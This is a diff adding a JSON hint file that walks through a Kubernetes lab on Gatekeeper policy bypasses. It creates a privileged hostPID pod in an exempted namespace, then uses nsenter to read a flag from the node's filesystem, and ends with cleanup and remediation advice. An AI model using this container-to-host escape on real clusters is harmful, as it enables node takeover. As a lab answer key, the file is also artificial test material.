@@ -1,0 +1,41 @@
+[
+  {
+    "title": "Check you are on the lab cluster",
+    "cmd": "kubectl config current-context",
+    "explain": "Must print `kind-seclab`. If it prints anything else (or an error), run `export KUBECONFIG=\"$PWD/.lab/kubeconfig-local\"` from the project folder first; every new terminal needs this again."
+  },
+  {
+    "title": "Make sure the scenario is seeded",
+    "cmd": "kubectl get ns adm-payments adm-staging adm-ops-tools\nkubectl get constraints -o custom-columns='NAME:.metadata.name,ACTION:.spec.enforcementAction,EXCLUDED:.spec.match.excludedNamespaces'",
+    "explain": "Three `Active` namespaces and the three `adm-` constraints. If they are missing, run `./setup.sh --scenario k8s-03-admission-control-and-policy-bypasses` and wait for Gatekeeper to become ready."
+  },
+  {
+    "title": "Name the two gaps you will combine",
+    "explain": "`adm-deny-privileged` excludes `adm-ops-tools` (the OPS-114 exemption), and `adm-deny-host-namespaces` is only `dryrun`, so `hostPID` is never refused. `adm-ops-tools` also has no Pod Security labels. So: a privileged + hostPID pod in `adm-ops-tools`."
+  },
+  {
+    "title": "Prove it with a dry run before creating anything",
+    "cmd": "kubectl -n adm-ops-tools run priv-test --image=alpine:3.23 --image-pull-policy=IfNotPresent --privileged --restart=Never --dry-run=server -o name --overrides='{\"spec\":{\"hostPID\":true}}' -- sleep 1",
+    "explain": "Prints `pod/priv-test` (admitted, nothing stored). If you get a Gatekeeper or PodSecurity denial, check the namespace: only `adm-ops-tools` has both gaps."
+  },
+  {
+    "title": "Create the node-debug pod",
+    "cmd": "kubectl -n adm-ops-tools apply -f - <<'EOF'\napiVersion: v1\nkind: Pod\nmetadata:\n  name: node-debug\nspec:\n  hostPID: true\n  containers:\n  - name: shell\n    image: alpine:3.23\n    imagePullPolicy: IfNotPresent\n    command: [\"sleep\", \"3600\"]\n    securityContext:\n      privileged: true\nEOF\nkubectl -n adm-ops-tools wait --for=condition=Ready pod/node-debug --timeout=60s",
+    "explain": "Wait for `condition met`. `AlreadyExists` means an earlier attempt is still there: reuse it, or delete it with `--now` and apply again."
+  },
+  {
+    "title": "Read the flag through the node's mount namespace",
+    "cmd": "kubectl -n adm-ops-tools exec node-debug -- nsenter -t 1 -m -- cat /var/lib/adm-lab/flag; echo",
+    "explain": "The single line printed is the CSL{...} value: submit it. `No such file or directory` means you read the container's own filesystem (you forgot `nsenter -t 1 -m`); `Permission denied` means the pod is missing `privileged: true` or `hostPID: true`."
+  },
+  {
+    "title": "Optional evidence: the dry-run constraint saw it, after the fact",
+    "cmd": "sleep 90\nkubectl get k8sadmhostnamespaces adm-deny-host-namespaces -o jsonpath='{range .status.violations[*]}{.enforcementAction} {.namespace}/{.name}: {.message}{\"\\n\"}{end}'",
+    "explain": "Expect `dryrun adm-ops-tools/node-debug: hostPID is not allowed`. Gatekeeper's audit runs on a timer, so wait another minute if it is empty."
+  },
+  {
+    "title": "Clean up",
+    "cmd": "kubectl -n adm-ops-tools delete pod node-debug --now",
+    "explain": "Leaves the scenario as you found it. In the report, the fixes are: remove the blanket exemption (scope it to the DaemonSet's image and ServiceAccount), switch `adm-deny-host-namespaces` to `deny`, and label every `adm-` namespace with Pod Security `baseline` or `restricted`."
+  }
+]
